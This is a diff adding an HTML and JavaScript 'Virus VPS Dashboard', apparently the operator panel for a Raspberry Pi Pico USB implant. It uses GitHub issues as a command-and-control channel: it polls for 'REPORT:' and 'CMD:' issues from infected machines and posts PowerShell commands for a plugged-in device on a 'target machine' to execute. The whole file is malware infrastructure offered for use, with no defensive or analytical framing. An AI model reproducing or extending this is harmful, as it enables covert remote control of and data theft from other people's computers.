@@ -1,0 +1,184 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Virus VPS Dashboard</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: #0a0a0a;
+            color: #e0e0e0;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .header {
+            background: #1a1a2e;
+            padding: 20px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            border: 1px solid #16213e;
+        }
+        .header h1 { color: #e94560; font-size: 24px; margin-bottom: 5px; }
+        .header p { color: #888; font-size: 14px; }
+        .stats { display: flex; gap: 15px; margin-bottom: 20px; flex-wrap: wrap; }
+        .stat-card {
+            background: #1a1a2e; padding: 15px 20px; border-radius: 10px;
+            border: 1px solid #16213e; flex: 1; min-width: 150px;
+        }
+        .stat-card h3 { color: #888; font-size: 12px; text-transform: uppercase; margin-bottom: 5px; }
+        .stat-card p { font-size: 28px; font-weight: bold; color: #e94560; }
+        .command-box {
+            background: #1a1a2e; padding: 20px; border-radius: 10px;
+            border: 1px solid #16213e; margin-bottom: 20px;
+        }
+        .command-box h3 { color: #e94560; margin-bottom: 10px; font-size: 16px; }
+        .command-box .input-row { display: flex; gap: 10px; }
+        .command-box input {
+            flex: 1; padding: 12px 15px; border-radius: 5px;
+            border: 1px solid #16213e; background: #0a0a0a;
+            color: #e0e0e0; font-size: 14px; font-family: 'Courier New', monospace;
+        }
+        .command-box button {
+            background: #e94560; color: white; border: none;
+            padding: 12px 25px; border-radius: 5px; cursor: pointer;
+            font-size: 14px; font-weight: bold;
+        }
+        .command-box button:hover { background: #c73650; }
+        .command-box .status { margin-top: 10px; font-size: 13px; color: #888; }
+        .reports {
+            background: #1a1a2e; padding: 20px; border-radius: 10px;
+            border: 1px solid #16213e; max-height: 50vh; overflow-y: auto;
+        }
+        .reports h3 { color: #e94560; margin-bottom: 15px; font-size: 16px; }
+        .report-item {
+            background: #16213e; padding: 15px; margin-bottom: 10px;
+            border-radius: 8px; border-left: 3px solid #e94560;
+        }
+        .report-item .time { color: #e94560; font-size: 12px; margin-bottom: 5px; }
+        .report-item pre { color: #a8e6cf; font-size: 13px; white-space: pre-wrap; word-break: break-all; }
+        .btn-clear {
+            background: #e94560; color: white; border: none;
+            padding: 10px 20px; border-radius: 5px; cursor: pointer;
+            font-size: 14px; margin-top: 15px;
+        }
+        .btn-clear:hover { background: #c73650; }
+        .empty { text-align: center; padding: 40px; color: #666; }
+        .live-dot {
+            display: inline-block; width: 10px; height: 10px;
+            background: #e94560; border-radius: 50%; margin-right: 8px;
+            animation: pulse 2s infinite;
+        }
+        @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.3; } }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <h1><span class="live-dot"></span>Virus VPS Dashboard</h1>
+        <p>Reports & remote commands via GitHub</p>
+    </div>
+
+    <div class="stats">
+        <div class="stat-card">
+            <h3>Total Reports</h3>
+            <p id="totalReports">0</p>
+        </div>
+        <div class="stat-card">
+            <h3>Last Report</h3>
+            <p id="lastReport" style="font-size:16px">None</p>
+        </div>
+    </div>
+
+    <div class="command-box">
+        <h3>🖥️ Remote Command</h3>
+        <div class="input-row">
+            <input type="text" id="commandInput" placeholder="Enter PowerShell command... e.g. Get-Process, dir C:\" />
+            <button onclick="sendCommand()">Execute</button>
+        </div>
+        <div class="status" id="cmdStatus"></div>
+    </div>
+
+    <div class="reports">
+        <h3>📡 Reports</h3>
+        <div id="reportList">
+            <div class="empty"><p>Loading...</p></div>
+        </div>
+    </div>
+
+    <button class="btn-clear" onclick="clearReports()">Clear All Reports</button>
+
+    <script>
+        const OWNER = "phkong2134-sudo";
+        const REPO = "virus-vps";
+        const GITHUB_API = `https://api.github.com/repos/${OWNER}/${REPO}`;
+
+        function getIssues() {
+            return fetch(`${GITHUB_API}/issues?state=open&per_page=100`)
+                .then(r => r.json());
+        }
+
+        function renderReports(issues) {
+            const reports = issues.filter(i => i.title.startsWith("REPORT:"));
+            const cmdOutputs = issues.filter(i => i.title.startsWith("CMD:"));
+            const all = [...cmdOutputs, ...reports].reverse();
+            
+            document.getElementById('totalReports').textContent = all.length;
+            document.getElementById('lastReport').textContent = all.length ? all[0].created_at.substring(0,16) : 'None';
+            
+            const list = document.getElementById('reportList');
+            if (all.length === 0) {
+                list.innerHTML = '<div class="empty"><p>No reports yet. Plug in the Pico to a target machine.</p></div>';
+                return;
+            }
+            
+            list.innerHTML = all.map(i => `
+                <div class="report-item">
+                    <div class="time">${i.created_at} — #${i.number}</div>
+                    <pre>${i.title.replace(/^(REPORT:|CMD:)/, '')}\n\n${(i.body || '').replace(/\\n/g, '\n')}</pre>
+                </div>
+            `).join('');
+        }
+
+        async function sendCommand() {
+            const cmd = document.getElementById('commandInput').value.trim();
+            if (!cmd) {
+                document.getElementById('cmdStatus').textContent = 'Please enter a command';
+                return;
+            }
+            const resp = await fetch(`${GITHUB_API}/issues`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    title: `CMD: ${cmd}`,
+                    body: 'Remote command from dashboard',
+                    labels: ['command']
+                })
+            });
+            const issue = await resp.json();
+            document.getElementById('cmdStatus').textContent = `✅ Command sent! Issue #${issue.number} created. Waiting for device to execute...`;
+            document.getElementById('commandInput').value = '';
+        }
+
+        async function clearReports() {
+            const issues = await getIssues();
+            const reportIssues = issues.filter(i => i.title.startsWith("REPORT:") || i.title.startsWith("CMD:"));
+            for (const issue of reportIssues) {
+                await fetch(`${GITHUB_API}/issues/${issue.number}`, { method: 'PATCH', body: JSON.stringify({ state: 'closed' }) });
+            }
+            location.reload();
+        }
+
+        function refresh() {
+            getIssues().then(renderReports);
+        }
+
+        document.getElementById('commandInput').addEventListener('keypress', e => {
+            if (e.key === 'Enter') sendCommand();
+        });
+
+        refresh();
+        setInterval(refresh, 5000);
+    </script>
+</body>
+</html>
